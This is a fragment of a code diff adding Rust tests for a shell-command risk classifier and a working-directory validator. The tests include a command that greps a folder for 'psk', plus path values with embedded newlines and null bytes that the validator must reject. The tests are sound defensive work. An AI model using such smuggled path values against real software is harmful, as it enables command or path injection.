+            "cd '/home/emma/Meine Bilder' && rg psk | less",
+        ] {
+            let a = at(Some(&docs), cmd);
+            assert_eq!(a.risk, Risk::Read, "{cmd}: {}", a.reason);
+        }
+    }
+
+    #[test]
+    fn only_an_absolute_directory_is_taken() {
+        let c = |s: &str| reported_cwd(Some(s.to_string()));
+        assert_eq!(c("/home/emma/a b").as_deref(), Some("/home/emma/a b"));
+        for odd in ["", "a", "~", "./x", "$HOME", "/a\0b", "/a\nb"] {
+            assert_eq!(c(odd), None, "{odd:?}");
+        }
+        assert_eq!(c(&format!("/{}", "a".repeat(5000))), None);
+        assert_eq!(reported_cwd(None), None);
     }
 
     #[test]
